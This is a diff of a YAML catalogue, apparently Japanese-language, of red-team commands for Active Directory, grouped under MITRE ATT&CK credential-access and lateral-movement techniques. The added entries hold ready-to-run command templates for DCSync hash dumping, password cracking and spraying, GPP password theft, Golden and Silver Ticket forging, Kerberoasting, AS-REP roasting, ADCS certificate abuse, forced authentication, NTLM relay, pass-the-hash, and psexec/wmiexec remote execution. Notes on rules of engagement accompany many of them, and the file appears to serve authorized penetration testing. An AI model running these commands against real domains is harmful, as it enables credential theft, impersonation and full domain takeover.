         url: https://www.thehacker.recipes/ad/movement/credentials/dumping/dcsync
     samples:
       - type: cmd
-        id: 13-13
+        id: 13-18
         label: 【高リスク】mimikatzでDCSync実行
         text: mimikatz.exe "lsadump::dcsync /domain:{{DOMAIN}} /user:{{USER}}"
       - type: note
-        id: 13-14
+        id: 13-19
         label: 【ROE必須】DCSyncの前提と影響
         text: DCSyncはDRS（Directory Replication Service）のレプリケーション権限が必要で、Domain Admin等またはGetNCChanges権限を委任されたアカウントが対象になる。DCの負荷と認証ログ（4662等）への影響を確認し、ROEで対象ドメインとアカウントを限定する。取得したハッシュは暗号化保管し、検証後は速やかに削除する。
+      - type: cmd
+        id: 13-20
+        label: 【高リスク】secretsdump.pyでDCSync（置換必須）
+        text: proxychains4 secretsdump.py -just-dc {{DOMAIN}}/{{USER}}:'<PASSWORD>'@{{RHOST}}
+  - phase: 13
+    technique: T1110.002
+    technique_name: Password Cracking
+    references:
+      - label: MITRE ATT&CK T1110.002
+        url: https://attack.mitre.org/techniques/T1110/002/
+      - label: Atomic Red Team T1110.002
+        url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.002/T1110.002.md
+      - label: 'Orange Cyberdefense AD Mindmap: crack_hash.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/crack_hash.md
+    samples:
+      - type: cmd
+        id: 13-21
+        label: hashcatでNTLMハッシュを解析
+        text: hashcat -m 1000 -a 0 ntlm.txt rockyou.txt
+      - type: cmd
+        id: 13-22
+        label: hashcatでNetNTLMv2を解析
+        text: hashcat -m 5600 -a 0 netntlmv2.txt rockyou.txt
+      - type: cmd
+        id: 13-23
+        label: hashcatでKerberos TGSを解析
+        text: hashcat -m 13100 -a 0 tgs.txt rockyou.txt
+      - type: cmd
+        id: 13-24
+        label: hashcatでAS-REPを解析
+        text: hashcat -m 18200 -a 0 asrep.txt rockyou.txt
+      - type: cmd
+        id: 13-25
+        label: johnでNTLMハッシュを解析
+        text: john --format=nt ntlm.txt --wordlist=rockyou.txt
+      - type: note
+        id: 13-26
+        label: 【ROE必須】ハッシュ解析の前提と取扱い
+        text: hashcat や john は取得済みハッシュをオフライン環境で解析するために使う。解析対象のハッシュ種別と件数を ROE で限定し、辞書・ルールは許可された環境で用意する。解析結果は資格情報そのものとして扱い、検証後はハッシュと結果を削除し、パスワード変更の要否を報告する。
+  - phase: 13
+    technique: T1110.003
+    technique_name: Password Spraying
+    references:
+      - label: MITRE ATT&CK T1110.003
+        url: https://attack.mitre.org/techniques/T1110/003/
+      - label: Atomic Red Team T1110.003
+        url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.003/T1110.003.md
+      - label: 'Orange Cyberdefense AD Mindmap: valid_user.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/valid_user.md
+    samples:
+      - type: cmd
+        id: 13-27
+        label: 【高リスク】nxcでパスワードスプレー（置換必須）
+        text: proxychains4 nxc smb {{RHOST}} -u users.txt -p '<PASSWORD>' --continue-on-success
+      - type: cmd
+        id: 13-28
+        label: 【高リスク】kerbruteでパスワードスプレー（置換必須）
+        text: kerbrute passwordspray -d {{DOMAIN}} users.txt '<PASSWORD>'
+      - type: note
+        id: 13-29
+        label: 【ROE必須】パスワードスプレーとロックアウトの前提
+        text: パスワードスプレーは少数のパスワードを多数のユーザーへ試行するため、ロックアウト閾値と観測ウィンドウ、対象ユーザー、試行回数・間隔を事前に ROE で確認する。閾値を超える試行や本番アカウントへの継続的な試行は行わず、認証ログとロックアウト発生有無を監視する。検証後は結果を記録し、取得成功したアカウントのパスワード変更を推奨する。
   - phase: 13
     technique: T1552.001
     technique_name: Credentials In Files
@@ -1742,11 +1897,11 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.md
     samples:
       - type: cmd
-        id: 13-15
+        id: 13-30
         label: 【要確認】Web設定ファイルのパスワード検索
         text: findstr /s /i /m "password" C:\inetpub\wwwroot\*.config
       - type: note
-        id: 13-16
+        id: 13-31
         label: 【高リスク】ファイル内資格情報の探索
         text: 構成ファイル・スクリプト・展開パッケージ・unattend.xml等に平文のパスワードや接続文字列が残っている場合がある。探索範囲をROEで許可されたディレクトリに限定し、見つけた資格情報はテキストへ転記せず、検証後に変更と棚卸しを推奨する。
   - phase: 13
@@ -1759,11 +1914,11 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.002/T1552.002.md
     samples:
       - type: cmd
-        id: 13-17
+        id: 13-32
         label: 【要確認】自動ログオンの平文パスワード確認
         text: reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
       - type: note
-        id: 13-18
+        id: 13-33
         label: レジストリ内資格情報の探索観点
         text: WinlogonのAutoAdminLogonとDefaultPassword、PuTTYセッション、VNC、SNMPコミュニティ名、スケジュールタスクの保存資格情報などに平文や弱い保護の資格情報が残る場合がある。レジストリ全体の一括検索は負荷と秘匿情報の取得範囲が大きくなるため、対象キーと用途をROEで限定し、見つけた値は転記しない。
   - phase: 13
@@ -1774,15 +1929,21 @@ entries:
         url: https://attack.mitre.org/techniques/T1552/006/
       - label: Atomic Red Team T1552.006
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.006/T1552.006.md
+      - label: 'Orange Cyberdefense AD Mindmap: know_vuln_auth.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/know_vuln_auth.md
     samples:
       - type: cmd
-        id: 13-19
+        id: 13-34
         label: 【高リスク】【要確認】SYSVOLのcpassword検索
         text: findstr /s /i /m "cpassword" \\{{RHOST}}\SYSVOL\*.xml
       - type: note
-        id: 13-20
+        id: 13-35
         label: 【ROE必須】GPP cpassword探索の前提
         text: グループポリシー設定（GPP）のcpasswordはSYSVOL上のXML（Groups.xml等）に保存され、既知のAES鍵で復号可能な場合がある。読み取りは許可されたDCと共有に限定し、取得したXMLは資格情報を含むため検査後に削除する。MS14-025以降は未設定が原則だが、移行環境では残存を確認する。
+      - type: cmd
+        id: 13-36
+        label: 【高リスク】Get-GPPPassword.pyでGPP資格情報を取得（置換必須）
+        text: proxychains4 Get-GPPPassword.py {{DOMAIN}}/{{USER}}:'<PASSWORD>'@{{RHOST}}
   - phase: 13
     technique: T1555.003
     technique_name: Credentials from Web Browsers
@@ -1795,11 +1956,11 @@ entries:
         url: https://www.thehacker.recipes/ad/movement/credentials/dumping/web-browsers
     samples:
       - type: note
-        id: 13-21
+        id: 13-37
         label: ブラウザ資格情報の取得手順（ROE確認）
         text: ブラウザ保存資格情報は対象ブラウザ・プロファイル・OS権限の前提を確認し、ROEで許可された範囲で取得手順を定める。Chrome/EdgeのLogin DataはDPAPIやApp-Bound Encryptionで保護され、複製だけでは復号できない環境がある。取得した複製は用途を限定して管理し、作業終了後は速やかに削除する。
       - type: cmd
-        id: 13-22
+        id: 13-38
         label: 【高リスク】Chrome保存資格情報DBを複製
         text: cmd.exe /c copy /y "%LOCALAPPDATA%\Google\Chrome\User Data\Default\Login Data" C:\Temp\login.db
   - phase: 13
@@ -1814,7 +1975,7 @@ entries:
         url: https://www.thehacker.recipes/ad/movement/credentials/dumping/windows-credential-manager
     samples:
       - type: cmd
-        id: 13-23
+        id: 13-39
         label: 保存済み資格情報の一覧（cmdkey）
         text: cmdkey /list
   - phase: 13
@@ -1829,21 +1990,25 @@ entries:
         url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/trusts.md
     samples:
       - type: cmd
-        id: 13-24
+        id: 13-40
         label: 【高リスク】Golden Ticket発行（置換必須）
         text: mimikatz.exe "kerberos::golden /user:administrator /domain:{{DOMAIN}} /sid:<DOMAIN_SID> /krbtgt:<KRBTGT_NTLM> /id:500 /ptt" "exit"
       - type: cmd
-        id: 13-25
+        id: 13-41
         label: 【高リスク】ドメイントラストキーを取得
         text: mimikatz.exe "lsadump::trust /patch" "exit"
       - type: cmd
-        id: 13-26
+        id: 13-42
         label: 【高リスク】SID-History付きGolden Ticket（置換必須）
         text: mimikatz.exe "kerberos::golden /user:administrator /domain:{{DOMAIN}} /sid:<DOMAIN_SID> /sids:<TARGET_DOMAIN_SID>-519 /krbtgt:<KRBTGT_NTLM> /ptt" "exit"
       - type: note
-        id: 13-27
+        id: 13-43
         label: 【ROE必須】トラスト悪用の前提と検知
         text: lsadump::trust /patch で取得したトラストキーや SID-History 付き Golden Ticket は、親ドメイン／信頼関係のあるドメインへの権限昇格に使われる。対象ドメイン・信頼方向・SID を事前に確認し、ROE で許可された範囲に限定する。検証後はチケットを破棄し、krbtgt パスワード変更の要否とログオン／Kerberos ログを確認する。
+      - type: cmd
+        id: 13-44
+        label: 【高リスク】ticketer.pyでGolden Ticketを生成（置換必須）
+        text: proxychains4 ticketer.py -nthash <KRBTGT_NTLM> -domain-sid <DOMAIN_SID> -domain {{DOMAIN}} administrator
   - phase: 13
     technique: T1558.002
     technique_name: Silver Ticket
@@ -1854,7 +2019,7 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1558.002/T1558.002.md
     samples:
       - type: cmd
-        id: 13-28
+        id: 13-45
         label: 【高リスク】Silver Ticket発行（置換必須）
         text: mimikatz.exe "kerberos::golden /user:administrator /domain:{{DOMAIN}} /sid:<DOMAIN_SID> /rc4:<SERVICE_NTLM> /target:{{RHOST}} /service:cifs /ptt" "exit"
   - phase: 13
@@ -1871,17 +2036,25 @@ entries:
         url: https://www.thehacker.recipes/ad/movement/kerberos/kerberoast
     samples:
       - type: cmd
-        id: 13-29
+        id: 13-46
         label: 【高リスク】SPN設定アカウントの列挙
         text: powershell.exe -nop -c "Get-ADUser -LDAPFilter '(servicePrincipalName=*)' -Properties ServicePrincipalName | Select-Object Name,ServicePrincipalName"
       - type: note
-        id: 13-30
+        id: 13-47
         label: 【ROE必須】Kerberoastingの前提と検知
         text: KerberoastingはSPNを持つサービスアカウントのTGS-REPを取得し、オフラインでパスワード解析を試みる。対象DC・アカウント・解析範囲をROEで限定し、TGS要求（4769等）の急増とRC4利用が検知されることを確認する。解析結果の資格情報は保存せず、検証後はパスワード変更を推奨する。
       - type: cmd
-        id: 13-31
+        id: 13-48
         label: 【高リスク】RubeusでKerberoast
         text: Rubeus.exe kerberoast /outfile:C:\Temp\kerberoast.txt
+      - type: cmd
+        id: 13-49
+        label: 【高リスク】GetUserSPNs.pyでKerberoast（置換必須）
+        text: proxychains4 GetUserSPNs.py -request -dc-ip {{RHOST}} {{DOMAIN}}/{{USER}}:'<PASSWORD>'
+      - type: cmd
+        id: 13-50
+        label: 【高リスク】targetedKerberoast.pyでACL経由のKerberoast（置換必須）
+        text: proxychains4 targetedKerberoast.py -d {{DOMAIN}} -u {{USER}} -p '<PASSWORD>'
   - phase: 13
     technique: T1558.004
     technique_name: AS-REP Roasting
@@ -1896,17 +2069,21 @@ entries:
         url: https://www.thehacker.recipes/ad/movement/kerberos/asreproast
     samples:
       - type: cmd
-        id: 13-32
+        id: 13-51
         label: 【高リスク】事前認証無効アカウントの列挙
         text: powershell.exe -nop -c "Get-ADUser -LDAPFilter '(&(objectCategory=person)(objectClass=user)(userAccountControl:1.2.840.113556.1.4.803:=4194304))' -Properties SamAccountName | Select-Object SamAccountName"
       - type: note
-        id: 13-33
+        id: 13-52
         label: 【ROE必須】AS-REP Roastingの前提と検知
         text: AS-REP Roastingは事前認証（Kerberos pre-auth）を無効にしたアカウントへAS-REQを送り、暗号化されたAS-REPをオフライン解析する。対象アカウントとDCをROEで限定し、事前認証無効の設定と4768のログを確認する。取得したハッシュは暗号化保管し、検証後は速やかに削除する。
       - type: cmd
-        id: 13-34
+        id: 13-53
         label: 【高リスク】RubeusでAS-REP Roast
         text: Rubeus.exe asreproast /format:hashcat /outfile:C:\Temp\asrep.txt
+      - type: cmd
+        id: 13-54
+        label: 【高リスク】GetNPUsers.pyでAS-REP Roast
+        text: proxychains4 GetNPUsers.py {{DOMAIN}}/ -usersfile users.txt -format hashcat -outputfile asrep.txt -dc-ip {{RHOST}}
   - phase: 13
     technique: T1649
     technique_name: Steal or Forge Authentication Certificates
@@ -1919,21 +2096,29 @@ entries:
         url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/adcs.md
     samples:
       - type: cmd
-        id: 13-35
+        id: 13-55
         label: CA情報の確認
         text: certutil.exe -TCAInfo
       - type: cmd
-        id: 13-36
+        id: 13-56
         label: 【要確認】脆弱な証明書テンプレートを列挙
         text: certify.exe find /vulnerable
       - type: cmd
-        id: 13-37
+        id: 13-57
         label: 【高リスク】証明書を要求（置換必須）
         text: certify.exe request /ca:<CA_SERVER>\<CA_NAME> /template:<TEMPLATE_NAME>
       - type: note
-        id: 13-38
+        id: 13-58
         label: 【ROE必須】ADCS悪用の前提と検知
         text: ADCS の ESC1 等は証明書テンプレートの誤設定を利用し、対象ユーザーになりすませる証明書を取得する。検証では対象 CA・テンプレート・要求ユーザーを ROE で限定し、取得した証明書と秘密鍵は用途を限定して管理する。検証後は不要な証明書を失効・削除し、CA とテンプレートの設定を変更しない。
+      - type: cmd
+        id: 13-59
+        label: 【要確認】certipyでADCSを列挙（置換必須）
+        text: proxychains4 certipy find -u {{USER}}@{{DOMAIN}} -p '<PASSWORD>' -dc-ip {{RHOST}}
+      - type: cmd
+        id: 13-60
+        label: 【高リスク】certipyで証明書を要求（置換必須）
+        text: proxychains4 certipy req -u {{USER}}@{{DOMAIN}} -p '<PASSWORD>' -target <CA_SERVER> -template <TEMPLATE_NAME> -ca <CA_NAME>
   - phase: 14
     technique: T1021.001
     technique_name: Remote Desktop Protocol
@@ -1961,6 +2146,8 @@ entries:
         url: https://attack.mitre.org/techniques/T1021/002/
       - label: Atomic Red Team T1021.002
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1021.002/T1021.002.md
+      - label: 'Orange Cyberdefense AD Mindmap: lat_move.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/lat_move.md
     samples:
       - type: cmd
         id: 14-03
@@ -1974,6 +2161,10 @@ entries:
         id: 14-05
         label: 管理共有C$の一覧
         text: dir \\{{RHOST}}\C$
+      - type: cmd
+        id: 14-06
+        label: 【高リスク】smbclient.pyでSMB接続（置換必須）
+        text: proxychains4 smbclient.py {{DOMAIN}}/{{USER}}:'<PASSWORD>'@{{RHOST}}
   - phase: 14
     technique: T1021.003
     technique_name: Distributed Component Object Model
@@ -1982,15 +2173,21 @@ entries:
         url: https://attack.mitre.org/techniques/T1021/003/
       - label: Atomic Red Team T1021.003
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1021.003/T1021.003.md
+      - label: 'Orange Cyberdefense AD Mindmap: lat_move.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/lat_move.md
     samples:
       - type: note
-        id: 14-06
+        id: 14-07
         label: 【高リスク】DCOM経由のリモート実行前提
         text: DCOMによるリモート実行はRPC（135番）と動的ポート、管理者権限、DCOMの起動・アクセス許可が必要になる。MMC20.ApplicationやShellWindows等の既存オブジェクトは環境により動作が異なるため、対象OSとサービス起動状態を確認し、ROEで許可されたホストに限定して検証する。
       - type: cmd
-        id: 14-07
+        id: 14-08
         label: 【要確認】RPCエンドポイントの到達確認
         text: powershell.exe -nop -c "Test-NetConnection -ComputerName {{RHOST}} -Port 135 -InformationLevel Detailed"
+      - type: cmd
+        id: 14-09
+        label: 【高リスク】dcomexec.pyでDCOM経由コマンド実行（置換必須）
+        text: proxychains4 dcomexec.py {{DOMAIN}}/{{USER}}:'<PASSWORD>'@{{RHOST}} "cmd.exe /c whoami"
   - phase: 14
     technique: T1021.004
     technique_name: SSH
@@ -2003,11 +2200,11 @@ entries:
         url: https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-ssh.html
     samples:
       - type: cmd
-        id: 14-08
+        id: 14-10
         label: OpenSSHでポート指定接続
         text: ssh.exe -p {{RPORT}} {{USER}}@{{RHOST}}
       - type: cmd
-        id: 14-09
+        id: 14-11
         label: SCPでリモートへファイル転送
         text: scp.exe -P {{RPORT}} C:\Temp\product.exe {{USER}}@{{RHOST}}:~/
   - phase: 14
@@ -2018,17 +2215,19 @@ entries:
         url: https://attack.mitre.org/techniques/T1021/006/
       - label: Atomic Red Team T1021.006
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1021.006/T1021.006.md
+      - label: 'Orange Cyberdefense AD Mindmap: lat_move.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/lat_move.md
     samples:
       - type: cmd
-        id: 14-10
+        id: 14-12
         label: Invoke-Commandでリモート実行
         text: powershell.exe -nop -c "Invoke-Command -ComputerName {{RHOST}} -ScriptBlock { hostname }"
       - type: cmd
-        id: 14-11
+        id: 14-13
         label: Enter-PSSessionで対話接続
         text: Enter-PSSession -ComputerName {{RHOST}}
       - type: note
-        id: 14-12
+        id: 14-14
         label: 資格情報を指定したInvoke-Command
         text: 'PowerShellで対話的に資格情報を入力してリモート実行する:
 
@@ -2038,9 +2237,13 @@ entries:
 
           PASSは固定マスクのため、パスワードはGet-Credentialのダイアログで入力し、スクリプトへ平文埋め込みしない。'
       - type: cmd
-        id: 14-13
+        id: 14-15
         label: winrsでリモートコマンド実行
         text: winrs.exe -r:{{RHOST}} cmd.exe
+      - type: cmd
+        id: 14-16
+        label: 【高リスク】nxcでWinRM経由コマンド実行（置換必須）
+        text: proxychains4 nxc winrm {{RHOST}} -u {{USER}} -p '<PASSWORD>' -x "whoami"
   - phase: 14
     technique: T1047
     technique_name: Windows Management Instrumentation
@@ -2049,19 +2252,25 @@ entries:
         url: https://attack.mitre.org/techniques/T1047/
       - label: Atomic Red Team T1047
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1047/T1047.md
+      - label: 'Orange Cyberdefense AD Mindmap: lat_move.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/lat_move.md
     samples:
       - type: cmd
-        id: 14-14
+        id: 14-17
         label: Invoke-CimMethodでリモート起動
         text: powershell.exe -nop -c "Invoke-CimMethod -ComputerName {{RHOST}} -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine='cmd.exe /c C:\Windows\Temp\product.exe'}"
       - type: note
-        id: 14-15
+        id: 14-18
         label: Invoke-WmiMethodでリモート起動
         text: '旧来のWMI（DCOM）経由でリモートプロセスを起動する。Windows PowerShell 5.1での例: Invoke-WmiMethod -ComputerName {{RHOST}} -Class Win32_Process -Name Create -ArgumentList ''cmd.exe /c C:\Windows\Temp\product.exe''。CIM/WinRMが使える環境ではInvoke-CimMethodを優先する。'
       - type: note
-        id: 14-16
+        id: 14-19
         label: リモートWMIの前提と確認
         text: リモートWMIには管理者権限、RPC/DCOM（135番）またはWinRM（5985/5986番）の疎通、ファイアウォール設定が必要。実行後はプロセス起動とWMI-Activityログを確認する。
+      - type: cmd
+        id: 14-20
+        label: 【高リスク】wmiexec.pyでWMI経由コマンド実行（置換必須）
+        text: proxychains4 wmiexec.py {{DOMAIN}}/{{USER}}:'<PASSWORD>'@{{RHOST}} "cmd.exe /c whoami"
   - phase: 14
     technique: T1072
     technique_name: Software Deployment Tools
@@ -2072,19 +2281,56 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1072/T1072.md
       - label: 'Orange Cyberdefense AD Mindmap: sccm.md'
         url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/sccm.md
+      - label: 'Orange Cyberdefense AD Mindmap: no_creds.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/no_creds.md
     samples:
       - type: cmd
-        id: 14-17
+        id: 14-21
         label: 【要確認】SCCMクライアントのサイト情報確認
         text: SharpSCCM.exe local site-info
       - type: cmd
-        id: 14-18
+        id: 14-22
         label: 【高リスク】SharpSCCMでクライアントプッシュ（置換必須）
         text: SharpSCCM.exe invoke client-push -mp <MANAGEMENT_POINT> -sc <SITE_CODE> -t <ATTACKER_IP>
       - type: note
-        id: 14-19
+        id: 14-23
         label: 【ROE必須】SCCMクライアントプッシュの前提
         text: SCCM のクライアントプッシュは管理ポイントから配布ポイント経由で端末にクライアントを導入させる仕組みで、悪用すると管理ポイントの権限で任意の端末へコマンドを実行させられる。検証では管理ポイント・サイトコード・対象端末と時間帯を ROE で限定し、待ち受け先と通信ログを記録する。検証後は作成されたデバイスや配布ジョブを管理コンソールで削除し、SharpSCCM の出力を保護する。
+      - type: cmd
+        id: 14-24
+        label: 【要確認】sccmhunterでSCCMを列挙（置換必須）
+        text: proxychains4 sccmhunter.py find -u {{USER}} -p '<PASSWORD>' -d {{DOMAIN}} -dc-ip {{RHOST}} -debug
+      - type: cmd
+        id: 14-25
+        label: 【要確認】PXEThiefで配布ポイントを調査（置換必須）
+        text: proxychains4 pxethief.py 2 <DISTRIBUTION_POINT_IP>
+  - phase: 14
+    technique: T1187
+    technique_name: Forced Authentication
+    references:
+      - label: MITRE ATT&CK T1187
+        url: https://attack.mitre.org/techniques/T1187/
+      - label: Atomic Red Team T1187
+        url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1187/T1187.md
+      - label: 'Orange Cyberdefense AD Mindmap: authenticated.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/authenticated.md
+    samples:
+      - type: cmd
+        id: 14-26
+        label: 【高リスク】PetitPotamで強制認証（置換必須）
+        text: proxychains4 petitpotam.py -d {{DOMAIN}} -u {{USER}} -p '<PASSWORD>' {{LHOST}} {{RHOST}}
+      - type: cmd
+        id: 14-27
+        label: 【高リスク】Coercerで強制認証（置換必須）
+        text: proxychains4 coercer.py -d {{DOMAIN}} -u {{USER}} -p '<PASSWORD>' -t {{RHOST}} -l {{LHOST}}
+      - type: cmd
+        id: 14-28
+        label: 【高リスク】PrinterBugで強制認証（置換必須）
+        text: proxychains4 printerbug.py {{DOMAIN}}/{{USER}}:'<PASSWORD>'@{{RHOST}} {{LHOST}}
+      - type: note
+        id: 14-29
+        label: 【ROE必須】強制認証の前提と検知
+        text: PetitPotam・Coercer・PrinterBug は対象ホストに認証要求を発生させ、待ち受け側で NTLM 認証を取得する。待ち受けアドレスと対象ホスト・プロトコルを ROE で限定し、SMB 署名や LDAP 署名の設定、認証ログとネットワーク検知を確認する。検証後は待ち受けを停止し、取得した認証情報を暗号化保管または削除する。
   - phase: 14
     technique: T1550.002
     technique_name: Pass the Hash
@@ -2097,7 +2343,7 @@ entries:
         url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/lat_move.md
     samples:
       - type: note
-        id: 14-20
+        id: 14-30
         label: 【高リスク】Pass the Hash（置換必須）
         text: '標準PsExecの-pは平文パスワード用でNTLMハッシュを直接渡せない。Windowsではmimikatzのsekurlsa::pthで認証トークンを注入し、起動した新しいコマンドプロンプトでPsExecを実行する:
 
@@ -2107,9 +2353,13 @@ entries:
 
           <NTLM_HASH>は実際の値へ置換が必要。資格情報の取扱いはROEに従い、検証後はログオンセッションを終了する。'
       - type: cmd
-        id: 14-21
+        id: 14-31
         label: 【高リスク】Overpass the HashでTGT取得（置換必須）
         text: Rubeus.exe asktgt /user:{{USER}} /domain:{{DOMAIN}} /rc4:<NTLM_HASH> /ptt
+      - type: cmd
+        id: 14-32
+        label: 【高リスク】impacket psexecでPass the Hash（置換必須）
+        text: proxychains4 psexec.py -hashes :<NTLM_HASH> {{DOMAIN}}/{{USER}}@{{RHOST}}
   - phase: 14
     technique: T1550.003
     technique_name: Pass the Ticket
@@ -2122,21 +2372,58 @@ entries:
         url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/lat_move.md
     samples:
       - type: cmd
-        id: 14-22
+        id: 14-33
         label: 【高リスク】mimikatzでチケット注入
         text: mimikatz.exe "kerberos::ptt C:\Temp\ticket.kirbi"
       - type: note
-        id: 14-23
+        id: 14-34
         label: 【ROE必須】Pass the Ticketの前提と検知
         text: Pass the Ticketは窃取・発行したKerberosチケット（TGT/TGS）を現在のログオンセッションへ注入して別ホストへ認証する。チケットの入手経路と対象サービスをROEで限定し、4624のログオン種別やチケット利用時刻を確認する。注入したチケットは検証後に破棄し、必要に応じてパスワード変更を推奨する。
       - type: cmd
-        id: 14-24
+        id: 14-35
         label: 【高リスク】Kerberosチケットをメモリからダンプ
         text: Rubeus.exe dump /service:krbtgt /nowrap
       - type: cmd
-        id: 14-25
+        id: 14-36
         label: 【高リスク】S4Uで委任先へ成りすまし（置換必須）
         text: Rubeus.exe s4u /ticket:<TICKET> /impersonateuser:administrator /msdsspn:cifs/<TARGET_HOST> /altservice:host,ldap,http /ptt
+      - type: cmd
+        id: 14-37
+        label: 【高リスク】KRB5CCNAMEでPass the Ticket
+        text: KRB5CCNAME=ticket.ccache proxychains4 secretsdump.py -k -no-pass {{DOMAIN}}/{{USER}}@{{RHOST}}
+      - type: cmd
+        id: 14-38
+        label: 【高リスク】getST.pyで委任チケットを取得（置換必須）
+        text: proxychains4 getST.py -spn cifs/{{RHOST}} -impersonate Administrator -dc-ip {{RHOST}} {{DOMAIN}}/{{USER}}:'<PASSWORD>'
+  - phase: 14
+    technique: T1557.001
+    technique_name: Name Resolution Poisoning and SMB Relay
+    references:
+      - label: MITRE ATT&CK T1557.001
+        url: https://attack.mitre.org/techniques/T1557/001/
+      - label: Atomic Red Team T1557.001
+        url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1557.001/T1557.001.md
+      - label: 'Orange Cyberdefense AD Mindmap: mitm.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/mitm.md
+      - label: 'The Hacker Recipes: NTLM Relay'
+        url: https://www.thehacker.recipes/ad/movement/ntlm/relay
+    samples:
+      - type: cmd
+        id: 14-39
+        label: 【ROE必須】responderで名前解決を傍受（置換必須）
+        text: responder -I <INTERFACE>
+      - type: cmd
+        id: 14-40
+        label: 【高リスク】mitm6でDHCPv6を広告
+        text: mitm6 -d {{DOMAIN}}
+      - type: cmd
+        id: 14-41
+        label: 【高リスク】ntlmrelayxでSMBリレー（SOCKS待受）
+        text: proxychains4 ntlmrelayx.py -tf smb_targets.txt -smb2support -socks
+      - type: note
+        id: 14-42
+        label: 【ROE必須】MITMとリレーの前提と検知
+        text: responder・mitm6・ntlmrelayx は名前解決や認証を傍受・リレーするため、対象セグメント・時間帯・許可するプロトコルを ROE で限定する。SMB 署名・LDAP 署名/チャネルバインディングの有無を確認し、認証イベントとネットワーク検知を記録する。検証後は待ち受けプロセスと SOCKS セッションを停止し、生成した設定や証明書を削除する。
   - phase: 14
     technique: T1563.002
     technique_name: RDP Hijacking
@@ -2149,11 +2436,11 @@ entries:
         url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/admin.md
     samples:
       - type: cmd
-        id: 14-26
+        id: 14-43
         label: 【高リスク】RDPセッションを引き継ぎ（置換必須）
         text: tscon.exe <SESSION_ID> /dest:<SESSION_NAME>
       - type: note
-        id: 14-27
+        id: 14-44
         label: 【ROE必須】RDPセッション乗っ取りの前提
         text: tscon.exe による既存 RDP セッションの引き継ぎは SYSTEM 権限と対象セッションの把握が必要で、利用中ユーザーを強制ログオフさせる可能性がある。query user でセッションを確認し、対象端末・時間帯・影響を ROE で限定する。検証後は接続状態とイベントログを確認し、奪ったセッションを終了して元の利用者へ影響が残らないようにする。
   - phase: 14
@@ -2164,17 +2451,19 @@ entries:
         url: https://attack.mitre.org/techniques/T1569/002/
       - label: Atomic Red Team T1569.002
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1569.002/T1569.002.md
+      - label: 'Orange Cyberdefense AD Mindmap: lat_move.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/lat_move.md
     samples:
       - type: cmd
-        id: 14-28
+        id: 14-45
         label: 【高リスク】PsExecでリモートコマンド実行
         text: psexec.exe -accepteula \\{{RHOST}} cmd.exe
       - type: cmd
-        id: 14-29
+        id: 14-46
         label: 【高リスク】PsExecでSYSTEM実行
         text: psexec.exe -accepteula \\{{RHOST}} -s cmd.exe
       - type: note
-        id: 14-30
+        id: 14-47
         label: 【高リスク】sc.exeでリモートサービス作成
         text: 'リモートでサービスを作成・開始し、出力を確認後に削除する:
 
@@ -2186,9 +2475,17 @@ entries:
 
           管理者権限とリモートRPCの疎通が必要。検証後は必ずサービスを削除する。'
       - type: note
-        id: 14-31
+        id: 14-48
         label: 【高リスク】CS psexec/psexec_psh
         text: Cobalt Strikeのpsexec/psexec_pshはサービス経由でBeaconを昇格実行する。psexecは既存管理共有とサービス作成、psexec_pshはサービス実行用のペイロードを生成する。SYSTEM実行となるためROEと検証後のサービス削除を確認する。
+      - type: cmd
+        id: 14-49
+        label: 【高リスク】psexec.pyでリモート実行（置換必須）
+        text: proxychains4 psexec.py {{DOMAIN}}/{{USER}}:'<PASSWORD>'@{{RHOST}}
+      - type: cmd
+        id: 14-50
+        label: 【高リスク】smbexec.pyでリモート実行（置換必須）
+        text: proxychains4 smbexec.py {{DOMAIN}}/{{USER}}:'<PASSWORD>'@{{RHOST}}
   - phase: 14
     technique: T1570
     technique_name: Lateral Tool Transfer
@@ -2199,11 +2496,11 @@ entries:
